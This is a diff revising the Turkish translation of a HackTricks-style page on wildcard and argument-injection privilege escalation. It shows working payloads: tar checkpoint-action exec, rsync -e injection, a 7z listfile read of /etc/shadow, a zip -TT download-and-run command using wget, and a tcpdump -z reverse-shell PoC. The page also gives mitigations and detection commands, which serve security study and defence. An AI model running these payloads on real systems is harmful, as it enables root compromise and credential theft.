@@ -1,14 +1,14 @@
-# Wildcards için Ek Hileler
+# <span class="translation-source-anchor" id="wildcards-spare-tricks"></span>Joker Karakterlerin Kötüye Kullanım Püf Noktaları
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Wildcard (aka *glob*) **argument injection**, ayrıcalıklı bir script'in `tar`, `chown`, `rsync`, `zip`, `7z` gibi bir Unix binary'sini tırnak içine alınmamış `*` gibi bir wildcard ile çalıştırması durumunda gerçekleşir.  
-> Shell, binary'yi çalıştırmadan **önce** wildcard'ı genişlettiğinden, çalışma dizininde dosya oluşturabilen bir attacker, `-` ile başlayan dosya adları oluşturabilir. Böylece bu adlar **veri yerine seçenekler** olarak yorumlanır ve rastgele flag'ler, hatta komutlar içeri sızdırılabilir.<sup>[[6]](#references)</sup>
-> Bu sayfa, 2023-2025 arasındaki en kullanışlı primitive'leri, güncel araştırmaları ve modern tespit yöntemlerini derler.
+> Joker karakter (*glob* olarak da bilinir) **argüman enjeksiyonu** , ayrıcalıklı bir betiğin `tar`, `chown`, `rsync`, `zip`, `7z`, … gibi bir Unix ikilisini `*` gibi tırnak içine alınmamış bir joker karakterle çalıştırması durumunda ortaya çıkar.  
+> Kabuk, ikiliyi çalıştırmadan **önce** joker karakteri genişlettiğinden, çalışma dizininde dosya oluşturabilen bir saldırgan, `-` ile başlayan dosya adları oluşturarak bunların **veri yerine seçenek** olarak yorumlanmasını sağlayabilir; böylece herhangi bir bayrağı, hatta komutları bile gizlice aktarabilir.<sup>[[6]](#references)</sup>
+> Bu sayfada 2023-2025 dönemi için en kullanışlı temel yöntemler, güncel araştırmalar ve modern tespit yöntemleri derlenmiştir.
 
 ## chown / chmod
 
-Wildcard ile genişletilen, seçenek gibi görünen bir dosya adını kullanarak `--reference` flag'ini suistimal edip **sahip/grup bilgisini veya izin bitlerini bir referans dosyasından kopyalayabilirsiniz**.<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
+Joker karakterle genişletilen seçenek gibi görünen bir dosya adı üzerinden `--reference` bayrağını kötüye kullanarak **başvuru dosyasındaki sahip/grup veya izin bitlerini kopyalayabilirsiniz** .<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -17,25 +17,25 @@ chmod 777 -- .drf.php
 touch -- "--reference=.drf.php"   # ← filename becomes an argument
 ```
 
-Root daha sonra şöyle bir şey çalıştırdığında:
+root daha sonra şuna benzer bir komut çalıştırdığında:
 
 ```bash
 chown -R alice:alice *.php
 chmod -R 644 *.php
 ```
 
-Genişletilmiş `--reference=.drf.php`, açıkça belirtilen sahibi/modu geçersiz kılar; böylece eşleşen dosyalar `.drf.php` dosyasındaki meta verileri devralır (ve yukarıdaki kurulumla saldırgan tarafından yazılabilir hâle gelir).<sup>[[6]](#references)</sup>
+Genişletilen `--reference=.drf.php`, açıkça belirtilen sahip/mod değerini geçersiz kılar ve eşleşen dosyaların meta verilerini `.drf.php` dosyasından devralmasına neden olur (yukarıdaki kurulumla dosyalar saldırgan tarafından yazılabilir hâle gelir).<sup>[[6]](#references)</sup>
 
-Yalnızca `chown` satırını değil, ayrıcalıklı yardımcı programın tamamını inceleyin. Sahiplik değişikliği set-user-ID veya set-group-ID bitlerini temizleyebilir; [POSIX, ayrıcalıklı durumu uygulamaya bağlı olarak tanımsız bırakır](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html). Aynı işte daha sonra çalıştırılan bir `chmod`, daha önce seçtiği dosyalarda bu bitleri geri yükleyerek sonucu değiştirebilir. Bunu çalıştırılabilir bir ayrıcalık yolu olarak değerlendirmeden önce gerçek komut sırasını, glob içeren yazılabilir dizini, etkilenen dosyayı ve bağlantı davranışını, ortaya çıkan sahip ve modu ve bağlamanın set-user-ID'yi etkinleştirip etkinleştirmediğini doğrulayın. Okunamayan bir yardımcı program, bu adımları belirsiz bırakır.
+Yalnızca `chown` satırını değil, ayrıcalıklı yardımcının tamamını inceleyin. Sahipliği değiştirmek, set-user-ID veya set-group-ID bitlerini temizleyebilir; [POSIX, ayrıcalıklı durumun nasıl ele alınacağını uygulamaya bırakır](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html). Aynı işte daha sonra çalıştırılan bir `chmod`, daha önce seçtiği dosyalarda bu bitleri yeniden ayarlayarak sonucu değiştirebilir. Bunu çalıştırılabilir bir ayrıcalık yükseltme yolu saymadan önce gerçek komut sırasını, yazılabilir glob dizinini, etkilenen dosyayı ve sembolik bağlantı davranışını, ortaya çıkan sahip ve modu ve bağlama noktasının set-user-ID kullanımına izin verip vermediğini doğrulayın. Yardımcı betik okunamıyorsa bu adımlar bilinmiyor demektir.
 
 *PoC ve araç*: [`wildpwn`](https://github.com/localh0t/wildpwn) (birleşik saldırı).<sup>[[7]](#references)</sup>
 Ayrıntılar için klasik DefenseCode makalesine de bakın.<sup>[[6]](#references)</sup>
 
 ---
 
-## Ayrıcalıklı bir betikte GNU `cp`
+## <span class="translation-source-anchor" id="gnu-cp-in-a-privileged-script"></span>Ayrıcalıklı bir betikte GNU `cp`
 
-Daha düşük ayrıcalıklı bir kullanıcının dizinde dosya adları oluşturabildiği durumlarda, çağıranın seçtiği çalışma dizininden yalın bir glob kullanarak kopyalama yapan root tarafından çalıştırılan bir betiği inceleyin. Örneğin: `cp .version * /etc/app/staged/`. GNU `cp`, `*` ile genişletilen ve tireyle başlayan bir dosya adını seçenek olarak ayrıştırabilir. `--preserve=mode` seçeneği, yeni kopyada kaynak mod bitlerini koruyabilir; `--target-directory` ise kopyalama hedefini değiştirebilir. Her iki etki de doğrulanmak için betiğin ilgili dalının, hedefin mevcut durumunun, etkin ayrıcalıkların, dosya sistemi politikasının ve GNU `cp` davranışının incelenmesini gerektirir; yalnızca bir sudo kuralının veya betiğin metni ayrıcalık yükseltmeyi kanıtlamaz. İşlenenlerin başına `./` eklemek veya seçenek ayrıştırmasını `--` ile sonlandırmak, GNU `cp` için tireyle başlayan adların seçenek olarak yorumlanmasını önler ([GNU Coreutils SSS](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` kılavuzu](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html)).
+Daha düşük ayrıcalıklara sahip bir kullanıcı burada dosya adları oluşturabiliyorsa, çağıranın seçtiği çalışma dizininden düz bir glob kullanarak kopyalama yapan root tarafından çalıştırılan bir betiği (örneğin `cp .version * /etc/app/staged/`) inceleyin. GNU `cp`, `*` genişletmesinden gelen ve tireyle başlayan bir dosya adını seçenek olarak ayrıştırabilir. `--preserve=mode` seçeneği, yeni bir kopyada kaynak dosyanın mod bitlerini koruyabilir; `--target-directory` ise kopyalama hedefini değiştirebilir. Her iki etkinin de doğrulanması için betiğin ilgili dalının, hedefin durumunun, etkin ayrıcalıkların, dosya sistemi politikasının ve GNU `cp` davranışının incelenmesi gerekir; yalnızca sudo kuralının veya betiğin metni, ayrıcalık yükseltildiğini kanıtlamaz. İşlenenlerin başına `./` eklemek veya seçenek ayrıştırmasını `--` ile sonlandırmak, GNU `cp` için bu tireyle başlayan adların seçenek olarak yorumlanmasını önler ([GNU Coreutils SSS](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` kılavuzu](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html)).
 
 ---
 
@@ -43,7 +43,7 @@ Daha düşük ayrıcalıklı bir kullanıcının dizinde dosya adları oluştura
 
 ### GNU tar
 
-GNU tar'ın **checkpoint** özelliğini ve checkpoint eylemlerini kötüye kullanarak keyfi komutlar çalıştırın.<sup>[[10]](#references)</sup>
+GNU tar'ın **checkpoint** özelliğini ve checkpoint eylemlerini kötüye kullanarak rastgele komutlar çalıştırın.<sup>[[10]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -53,38 +53,38 @@ touch -- "--checkpoint=1"
 touch -- "--checkpoint-action=exec=sh shell.sh"
 ```
 
-Root, örneğin `tar -czf /root/backup.tgz *` komutunu çalıştırdığında, `shell.sh` root olarak çalıştırılır.<sup>[[10]](#references)</sup>
+root örneğin `tar -czf /root/backup.tgz *` komutunu çalıştırdığında, `shell.sh` root olarak çalıştırılır.<sup>[[10]](#references)</sup>
 
-### bsdtar / macOS sıkıştırıcı geçersiz kılma uyarısı
+### <span class="translation-source-anchor" id="bsdtar--macos-compressor-override-caveat"></span>bsdtar / macOS sıkıştırıcısı geçersiz kılma uyarısı
 
-Yeni macOS sürümlerindeki varsayılan `tar` (`libarchive` tabanlı), GNU tar'ın `--checkpoint` arayüzünü sunmaz; ancak bsdtar, harici bir sıkıştırıcı seçmek için **--use-compress-program** seçeneğini belgeler.<sup>[[11]](#references)</sup>
+Yeni macOS sürümlerindeki varsayılan `tar` (`libarchive` tabanlı), GNU tar'ın `--checkpoint` arayüzünü *sunmaz* ; ancak bsdtar, harici bir sıkıştırıcı seçmek için **--use-compress-program** seçeneğini belgelendirir.<sup>[[11]](#references)</sup>
 
 ```bash
 # macOS example
 touch -- "--use-compress-program=sh"
 ```
-Ayrıcalıklı bir script `tar -cf backup.tar *` çalıştırdığında, bu komut `sh` dosyasını kurbanın `PATH` değişkeni üzerinden seçer ve bsdtar onu compressor olarak başlatır.<sup>[[11]](#references)</sup> Bu, option injection olduğunu kanıtlar; ancak tek başına güvenilir bir arbitrary-command primitive değildir: wildcard ile oluşturulan bir dosya adı `/` içeremez ve bsdtar, saldırganın seçtiği bir shell komutu yerine arşiv verisi sağlar. Code execution için ayrıca `PATH` üzerinden çözümlenen veya kullanışlı bir programı belirtebilen başka bir argüman kanalı üzerinden denetlenebilir bir executable gerekir.
+Ayrıcalıklı bir betik `tar -cf backup.tar *` çalıştırdığında, kurbanın `PATH` değişkeni üzerinden `sh`'yi seçer ve bsdtar bunu sıkıştırıcı olarak başlatır.<sup>[[11]](#references)</sup> Bu, seçenek enjeksiyonunu kanıtlar ancak tek başına güvenilir bir rastgele komut çalıştırma yöntemi değildir: joker karakterle oluşturulan bir dosya adı `/` içeremez ve bsdtar, saldırganın seçtiği bir kabuk komutu yerine arşiv verisi sağlar. Kod yürütmek için ayrıca `PATH` üzerinden çözümlenen, denetlenebilir bir çalıştırılabilir dosya ya da kullanışlı bir programı belirtebilecek başka bir argüman kanalı gerekir.
 
 ---
 
 ## rsync
 
-`rsync`, `-e` ve `--rsync-path` gibi komut satırı flag’leri aracılığıyla remote shell’i veya remote binary’yi geçersiz kılmanıza olanak tanır.<sup>[[12]](#references)</sup>
+`rsync`, `-e` ve `--rsync-path` gibi komut satırı seçenekleriyle uzak kabuğu veya uzak ikili dosyayı geçersiz kılmanıza olanak tanır.<sup>[[12]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
 touch -- "-e sh shell.sh"        # -e <cmd> => use <cmd> instead of ssh
 ```
 
-root dizini daha sonra `rsync -az * backup:/srv/` komutuyla arşivlerse, enjekte edilen flag uzak-shell mekanizması üzerinden bir shell çalıştırabilir.<sup>[[7]](#references)[[12]](#references)</sup>
+Kök kullanıcı daha sonra dizini `rsync -az * backup:/srv/` ile arşivlerse, enjekte edilen seçenek uzak kabuk mekanizması üzerinden bir kabuk çalıştırabilir.<sup>[[7]](#references)[[12]](#references)</sup>
 
-*PoC*: [`wildpwn`](https://github.com/localh0t/wildpwn) (`rsync` mode).
+*PoC*: [`wildpwn`](https://github.com/localh0t/wildpwn) (`rsync` modu).
 
 ---
 
 ## 7-Zip / 7z / 7za
 
-Ayrıcalıklı script, seçeneklerin ayrıştırılmasını durdurmak için wildcard'ın başına `--` ekleyerek *savunmacı* davransa bile, 7-Zip CLI dosya adının başına `@` eklenerek **file list files** kullanımını kabul eder. Bunu bir symlink ile birleştirerek *herhangi bir dosyayı dışarı sızdırabilirsiniz*.<sup>[[13]](#references)</sup>
+Ayrıcalıklı betik joker karakterin önüne `--` ekleyerek seçenek ayrıştırmayı durdurmak için *önlem alsa* bile, 7-Zip CLI dosya adının başına `@` ekleyerek **dosya listesi dosyalarını** kabul eder. Bunu bir sembolik bağlantıyla birleştirerek *istediğiniz dosyaları dışarı sızdırabilirsiniz*.<sup>[[13]](#references)</sup>
 
 ```bash
 # directory writable by low-priv user
@@ -93,23 +93,23 @@ ln -s /etc/shadow   root.txt      # file we want to read
 touch @root.txt                  # tells 7z to use root.txt as file list
 ```
 
-root buna benzer bir şey çalıştırırsa:
+Kök kullanıcı şuna benzer bir komut çalıştırırsa:
 
 ```bash
 7za a /backup/`date +%F`.7z -t7z -snl -- *
 ```
 
-7-Zip, `root.txt` dosyasını (→ `/etc/shadow`) dosya listesi olarak okumaya çalışır ve hata vererek çıkar; **içeriği stderr'e yazdırır**.<sup>[[13]](#references)</sup>
+7-Zip, `/etc/shadow` hedefine işaret eden `root.txt` dosyasını dosya listesi olarak okumaya çalışır ve hata vererek durur; **içeriği stderr akışına yazdırır**.<sup>[[13]](#references)</sup>
 
-Bu yöntem `-- *` kullanıldığında da çalışır; çünkü 7-Zip CLI, konumsal girdi olarak hem normal dosya adlarını hem de `@listfiles`'ı açıkça kabul eder. Bu nedenle `@root.txt` gibi bir dosya adı özel olarak işlenmeye devam eder.<sup>[[13]](#references)</sup>
+Bu durum `-- *` kullanıldığında da geçerlidir; çünkü 7-Zip CLI, konumsal girdi olarak hem normal dosya adlarını hem de `@listfiles` girdilerini açıkça kabul eder. Bu nedenle `@root.txt` gibi gerçek bir dosya adı yine özel olarak işlenir.<sup>[[13]](#references)</sup>
 
 ---
 
 ## zip
 
-Bir uygulama, kullanıcı denetimindeki dosya adlarını `zip`'e (joker karakter kullanarak veya `--` olmadan adları listeleyerek) aktardığında kullanılabilecek iki pratik yöntem vardır.<sup>[[2]](#references)[[3]](#references)</sup>
+Bir uygulama, kullanıcı denetimindeki dosya adlarını `zip`'e (joker karakter kullanarak veya adları `--` olmadan tek tek sıralayarak) aktardığında, işe yarar iki yöntem vardır.<sup>[[2]](#references)[[3]](#references)</sup>
 
-- Test kancasıyla RCE: `-T`, “arşivi test et” seçeneğini etkinleştirir ve `-TT <cmd>` test programını rastgele bir programla değiştirir (uzun biçimi: `--unzip-command <cmd>`). `-` ile başlayan dosya adları ekleyebiliyorsanız, kısa seçeneklerin ayrıştırılabilmesi için bayrakları ayrı dosya adlarına bölün.<sup>[[2]](#references)[[3]](#references)</sup>
+- Test kancasıyla RCE: `-T` “arşivi test et” seçeneğini etkinleştirir; `-TT <cmd>` test programını rastgele bir programla değiştirir (uzun biçimi: `--unzip-command <cmd>`). `-` ile başlayan dosya adları enjekte edebiliyorsanız kısa seçenek ayrıştırmasının çalışması için bayrakları farklı dosya adlarına bölün.<sup>[[2]](#references)[[3]](#references)</sup>
 
 ```bash
 # Attacker-controlled filenames (e.g., in an upload directory)
@@ -121,9 +121,9 @@ Bir uygulama, kullanıcı denetimindeki dosya adlarını `zip`'e (joker karakter
 ```
 
 Notlar
-- `'-T -TT <cmd>'` gibi tek bir dosya adı kullanmayı denemeyin — kısa seçenekler karakter karakter ayrıştırılır ve bu başarısız olur. Gösterildiği gibi ayrı token'lar kullanın.<sup>[[3]](#references)</sup>
-- Uygulama dosya adlarındaki eğik çizgileri kaldırıyorsa, yalın bir host/IP'den (`/index.html` varsayılan yolu) alın ve `-O` ile yerel olarak kaydedip ardından çalıştırın.<sup>[[3]](#references)</sup>
-- Token'larınızın nasıl işlendiğini anlamak için ayrıştırmayı `-sc` (işlenmiş argv'yi göster) veya `-h2` (daha fazla yardım) ile hata ayıklayabilirsiniz.<sup>[[3]](#references)</sup>
+- `'-T -TT <cmd>'` gibi tek bir dosya adı KULLANMAYIN — kısa seçenekler karakter karakter ayrıştırılır ve bu yöntem başarısız olur. Gösterildiği gibi ayrı belirteçler kullanın.<sup>[[3]](#references)</sup>
+- Uygulama dosya adlarındaki eğik çizgileri kaldırıyorsa, yalın bir ana makine/IP adresinden indirin (varsayılan yol `/index.html`) ve `-O` ile yerel olarak kaydedip ardından çalıştırın.<sup>[[3]](#references)</sup>
+- Belirteçlerinizin nasıl işlendiğini anlamak için ayrıştırmayı `-sc` (işlenmiş argv'yi göster) veya `-h2` (daha fazla yardım) ile hata ayıklayarak inceleyebilirsiniz.<sup>[[3]](#references)</sup>
 
 Örnek (zip 3.0'da yerel davranış).<sup>[[3]](#references)</sup>
 
@@ -132,33 +132,33 @@ zip test.zip -T '-TT wget 10.10.14.17/shell.sh' test.pcap    # fails to parse
 zip test.zip -T '-TT wget 10.10.14.17 -O s.sh; bash s.sh' test.pcap  # runs wget + bash
 ```
 
-- Data exfil/leak: Web katmanı `zip` stdout/stderr çıktısını yansıtıyorsa (naive wrapper'larda yaygındır), `--help` gibi enjekte edilen flag'ler veya hatalı seçeneklerden kaynaklanan hatalar HTTP yanıtında görünür; bu, command-line injection'ı doğrular ve payload ayarlamaya yardımcı olur.<sup>[[3]](#references)</sup>
+- Veri sızdırma/ifşa: Web katmanı `zip`'in stdout/stderr çıktısını (basit sarmalayıcılarda sıkça olduğu gibi) yanıt olarak döndürüyorsa, `--help` gibi enjekte edilen seçenekler veya hatalı seçeneklerin neden olduğu hatalar HTTP yanıtında görünür. Bu, komut satırı enjeksiyonunu doğrular ve yükü ayarlamayı kolaylaştırır.<sup>[[3]](#references)</sup>
 
 ---
 
-## Ek option-injection adayları
+## <span class="translation-source-anchor" id="additional-option-injection-candidates"></span>Ek seçenek enjeksiyonu adayları
 
-Ayrıcalıklı bir wrapper, yazılabilir bir dizini wildcard ile genişlettiğinde, belgelenmiş bu option hook'larını kontrol etmeye değer.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Ayrıcalıklı bir sarmalayıcı, yazılabilir bir dizini joker karakterle genişlettiğinde, belgelenmiş şu seçenek kancalarını kontrol etmekte fayda var.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
-| Binary | Suistimal edilecek flag | Etki |
+| İkili dosya | Kötüye kullanılacak bayrak | Etki |
 | --- | --- | --- |
-| `flock` | `-c <cmd>` | Bir shell'e komut dizgesi iletir |
-| `git`   | `-c core.sshCommand=<cmd>` | Git fetch/push işlemlerinde SSH yerine `<cmd>` kullanır |
-| `scp`   | `-S <program>` | Alternatif bir SSH uyumlu bağlantı programı kullanır |
+| `flock` | `-c <cmd>` | Bir kabuğa komut dizisi iletme |
+| `git`   | `-c core.sshCommand=<cmd>` | Git fetch/push için SSH yerine `<cmd>` kullanma |
+| `scp`   | `-S <program>` | SSH uyumlu alternatif bir bağlantı programı kullanma |
 
-Bu primitive'ler, klasik *tar/rsync/zip* örneklerinin ötesinde faydalı kontrollerdir.
+Bu temel araçlar, klasik *tar/rsync/zip* örneklerinin ötesinde kontrol edilmeye değer.
 
 ---
 
-## Güvenlik açığı bulunan wrapper'ları ve işleri araştırma
+## <span class="translation-source-anchor" id="hunting-vulnerable-wrappers-and-jobs"></span>Güvenlik açığı bulunan sarmalayıcıları ve işleri araştırma
 
-Yakın tarihli vaka incelemeleri ve tespit kılavuzları, wildcard/argv injection'ın artık yalnızca **cron + tar** sorunu olmadığını gösteriyor.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> Aynı hata sınıfı şuralarda da görülmeye devam ediyor:
+Yakın tarihli vaka incelemeleri ve tespit kılavuzları, joker karakter/argv enjeksiyonunun artık yalnızca bir **cron + tar** sorunu olmadığını gösteriyor.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> Aynı hata sınıfı şu alanlarda da görülmeye devam ediyor:
 
-- saldırganın kontrolündeki upload dizinlerinden "her şeyi zip/tar olarak indir" işlevi sunan web özellikleri
-- saldırganın kontrolündeki filename/filter alanlarını kullanan bir **tcpdump** wrapper'ı sunan vendor/appliance debug shell'leri
-- yazılabilir dizinlerde `tar`, `rsync`, `7z`, `zip`, `chown` veya `chmod` çalıştıran yedekleme ya da döndürme işleri
+- saldırganın denetimindeki yükleme dizinlerinden "her şeyi zip/tar olarak indir" özelliği sunan web işlevleri
+- saldırganın denetimindeki dosya adı/filtre alanlarını içeren bir **tcpdump** sarmalayıcısı sunan tedarikçi/cihaz hata ayıklama kabukları
+- yazılabilir dizinlerde `tar`, `rsync`, `7z`, `zip`, `chown` veya `chmod` komutlarını çalıştıran yedekleme ya da döndürme işleri
 
-Faydalı triage komutları (`pspy` çağrısı, belgelenmiş process/file-event ve interval flag'lerini kullanır).<sup>[[14]](#references)</sup>
+Yararlı ön inceleme komutları (`pspy` çağrısı, belgelenmiş işlem/dosya olayı ve aralık bayraklarını kullanır).<sup>[[14]](#references)</sup>
 
 ```bash
 # Hunt for interesting binaries fed with globs or positional user data
@@ -176,22 +176,22 @@ rg -n 'tcpdump|zip|tar|rsync' /etc/sudoers /etc/sudoers.d 2>/dev/null
 
 Hızlı sezgisel kurallar:
 
-- `-- *` birçok GNU aracı için iyi bir çözümdür, ancak `7z`/`7za` için **değildir**; çünkü `@listfiles` ayrı olarak ayrıştırılır.<sup>[[13]](#references)</sup>
-- `zip` için, kullanıcı denetimindeki dosya adlarını doğrudan listeleyen wrapper'ları arayın; shell glob olmasa bile kısa seçenekleri bölme (`-T` + `-TT <cmd>`) yöntemi çalışır.<sup>[[2]](#references)[[3]](#references)</sup>
-- `tcpdump` için, **çıktı dosyası adlarını**, **döndürme ayarlarını** veya **capture-file replay** argümanlarını denetlemenize izin veren wrapper'lara özellikle dikkat edin.<sup>[[18]](#references)</sup>
+- `-- *`, birçok GNU aracı için iyi bir çözümdür; ancak `7z`/`7za` için **geçerli değildir** , çünkü `@listfiles` ayrıca ayrıştırılır.<sup>[[13]](#references)</sup>
+- `zip` için, kullanıcı denetimindeki dosya adlarını doğrudan listeleyen sarmalayıcıları arayın; kısa seçeneklerin bölünmesi (`-T` + `-TT <cmd>`) kabuk joker karakteri olmadan da işe yarar.<sup>[[2]](#references)[[3]](#references)</sup>
+- `tcpdump` için, **çıktı dosyası adlarını**, **döndürme ayarlarını** veya **yakalama dosyasını yeniden oynatma** bağımsız değişkenlerini denetlemenize izin veren sarmalayıcılara özellikle dikkat edin.<sup>[[18]](#references)</sup>
 
 ---
 
-## tcpdump döndürme kancaları (-G/-W/-z): Wrapper'larda argv injection yoluyla RCE
+## <span class="translation-source-anchor" id="tcpdump-rotation-hooks--g-w-z-rce-via-argv-injection-in-wrappers"></span>tcpdump döndürme kancaları (-G/-W/-z): sarmalayıcılardaki argv enjeksiyonu üzerinden RCE
 
-Kısıtlı bir shell veya üretici wrapper'ı, kullanıcı denetimindeki alanları (ör. bir "file name" parametresi) katı alıntılama/doğrulama olmadan birleştirerek `tcpdump` komut satırı oluşturduğunda, fazladan `tcpdump` flag'leri ekleyebilirsiniz. `-G` (zamana dayalı döndürme), `-W` (dosya sayısını sınırlandırma) ve `-z <cmd>` (döndürme sonrası komut) birleşimi, `tcpdump`'ı çalıştıran kullanıcı olarak (cihazlarda genellikle root) rastgele komut yürütülmesini sağlar.<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
+Kısıtlı bir kabuk veya tedarikçi sarmalayıcısı, kullanıcı denetimindeki alanları (ör. bir "dosya adı" parametresi) katı alıntılama/doğrulama olmadan birleştirerek `tcpdump` komut satırını oluşturduğunda, fazladan `tcpdump` bayraklarını araya sıkıştırabilirsiniz. `-G` (zamana dayalı döndürme), `-W` (dosya sayısı sınırı) ve `-z <cmd>` (döndürme sonrası komut) birleşimi, tcpdump'ı çalıştıran kullanıcı olarak (cihazlarda çoğunlukla root) rastgele komut yürütülmesine olanak tanır.<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
 
-Ön koşullar:
+Preconditions:
 
-- `tcpdump`'a aktarılan `argv` değerini etkileyebilmeniz gerekir (ör. `/debug/tcpdump --filter=... --file-name=<HERE>` gibi bir wrapper aracılığıyla).<sup>[[4]](#references)[[18]](#references)</sup>
-- Wrapper, dosya adı alanındaki boşlukları veya `-` ile başlayan token'ları temizlememelidir.<sup>[[4]](#references)</sup>
+- `tcpdump`'a iletilen `argv` üzerinde etkide bulunabilirsiniz (ör. `/debug/tcpdump --filter=... --file-name=<HERE>` gibi bir sarmalayıcı aracılığıyla).<sup>[[4]](#references)[[18]](#references)</sup>
+- Sarmalayıcı, dosya adı alanındaki boşlukları veya `-` ile başlayan belirteçleri temizlemez.<sup>[[4]](#references)</sup>
 
-Klasik PoC (yazılabilir bir yoldaki reverse shell script'ini çalıştırır).<sup>[[4]](#references)[[18]](#references)</sup>
+Klasik PoC (yazılabilir bir yoldaki ters kabuk betiğini çalıştırır).<sup>[[4]](#references)[[18]](#references)</sup>
 
 ```sh
 # Reverse shell payload saved on the device (e.g., USB, tmpfs)
@@ -213,30 +213,30 @@ printf x | nc -u -6 [victim_ipv6] 1234
 
 Details:
 
-- `-G 1` her saniye döndürür ve `-W 1` bir döndürülmüş dosyadan sonra durur; capture işleminin döndürme gerçekleşmeden önce eşleşen bir paket alması gerekir.<sup>[[18]](#references)</sup>
-- `-z <cmd>` her döndürme işleminde post-rotate komutunu bir kez çalıştırır ve kapatılan savefile yolunu argüman olarak iletir; script/interpreter argüman işlemenin payload'ınızla eşleştiğinden emin olun.<sup>[[18]](#references)</sup>
+- `-G 1` her saniye döndürür ve `-W 1` döndürülen tek dosyadan sonra durur; döndürme gerçekleşmeden önce yakalamanın eşleşen bir paket alması gerekir.<sup>[[18]](#references)</sup>
+- `-z <cmd>` döndürme başına döndürme sonrası komutunu bir kez çalıştırır ve kapatılan kayıt dosyasının yolunu bağımsız değişken olarak iletir; betik/yorumlayıcı bağımsız değişkenlerinin işlenişinin yükünüzle uyumlu olduğundan emin olun.<sup>[[18]](#references)</sup>
 
-Çıkarılabilir medya gerektirmeyen varyantlar:
+Çıkarılabilir ortam gerektirmeyen varyantlar:
 
-- Dosya yazmak için başka bir primitive'iniz varsa (ör. çıktı yönlendirmesine izin veren ayrı bir komut wrapper'ı), script'inizi bilinen bir yola koyun ve `-z /path/script.sh` tetikleyin; gerekirse script'in `/bin/sh` çağırmasını sağlayın.<sup>[[18]](#references)</sup>
-- Bir vendor wrapper döndürülmüş yolun seçilmesine izin veriyorsa, bu yol kontrolünü yalnızca savefile argümanını yorumlayan bir post-rotate komutuyla birlikte denetleyin; tek başına yol kontrolü dosya içeriğini çalıştırmaz.<sup>[[18]](#references)</sup>
+- Dosya yazmak için başka bir ilkeliniz varsa (ör. çıktının yönlendirilmesine izin veren ayrı bir komut sarmalayıcısı), betiğinizi bilinen bir yola koyun ve `-z /path/script.sh` komutunu tetikleyin; gerekirse betiğin `/bin/sh`'yi çağırmasını sağlayın.<sup>[[18]](#references)</sup>
+- Bir üretici sarmalayıcısı döndürülen yolun seçilmesine izin veriyorsa, bu yol denetimini yalnızca kayıt dosyası bağımsız değişkenini yorumlayan bir döndürme sonrası komutla birlikte denetleyin; tek başına yol denetimi dosya içeriğini çalıştırmaz.<sup>[[18]](#references)</sup>
 
 ---
 
-## sudoers: tcpdump with wildcards/additional args → arbitrary write/read and root
+## <span class="translation-source-anchor" id="sudoers-tcpdump-with-wildcardsadditional-args--arbitrary-writeread-and-root"></span>sudoers: joker karakterler/ek bağımsız değişkenlerle tcpdump → keyfi yazma/okuma ve root erişimi
 
-Örnek sudoers anti-pattern:<sup>[[3]](#references)</sup>
+sudoers'ta kötü örnek:<sup>[[3]](#references)</sup>
 
 ```text
 (ALL : ALL) NOPASSWD: /usr/bin/tcpdump -c10 -w/var/cache/captures/*/<GUID-PATTERN> -F/var/cache/captures/filter.<GUID-PATTERN>
 ```
 
-Kural, tcpdump'ın belgelenmiş ayrıştırıcısında çeşitli seçeneklere izin verir:<sup>[[3]](#references)[[18]](#references)</sup>
-- `*` glob'u ve izin verici desenler yalnızca ilk `-w` argümanını kısıtlar. `tcpdump` birden fazla `-w` seçeneğini kabul eder; sonuncusu geçerli olur.<sup>[[3]](#references)[[18]](#references)</sup>
-- Kural diğer seçenekleri sabitlemez; dolayısıyla `-Z`, `-r`, `-V` vb. kullanılabilir.<sup>[[3]](#references)[[18]](#references)</sup>
+Kural, tcpdump'ın belgelenmiş ayrıştırıcısında kullanılabilecek birkaç seçeneği açık bırakır:<sup>[[3]](#references)[[18]](#references)</sup>
+- `*` globu ve esnek kalıplar yalnızca ilk `-w` bağımsız değişkenini kısıtlar. `tcpdump` birden fazla `-w` seçeneğini kabul eder; sonuncusu geçerli olur.<sup>[[3]](#references)[[18]](#references)</sup>
+- Kural diğer seçenekleri sabitlemez; bu nedenle `-Z`, `-r`, `-V` vb. seçeneklere izin verilir.<sup>[[3]](#references)[[18]](#references)</sup>
 
-İlgili temel işlevler aşağıda açıklanmıştır.<sup>[[3]](#references)[[18]](#references)</sup>
-- İkinci bir `-w` ile hedef yolu geçersiz kılma (ilk seçenek yalnızca sudoers koşulunu karşılar).<sup>[[3]](#references)[[18]](#references)</sup>
+İlgili ilkel işlemler aşağıda belgelenmiştir.<sup>[[3]](#references)[[18]](#references)</sup>
+- Hedef yolu ikinci bir `-w` ile geçersiz kılın (ilki yalnızca sudoers koşulunu karşılar).<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ \
@@ -244,7 +244,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Kısıtlı ağaçtan kaçmak için ilk `-w` içinde Path traversal.<sup>[[3]](#references)</sup>
+- Kısıtlanan dizin ağacından çıkmak için ilk `-w` içinde yol geçişi kullanın.<sup>[[3]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 \
@@ -252,7 +252,7 @@ sudo tcpdump -c10 \
   -F/var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
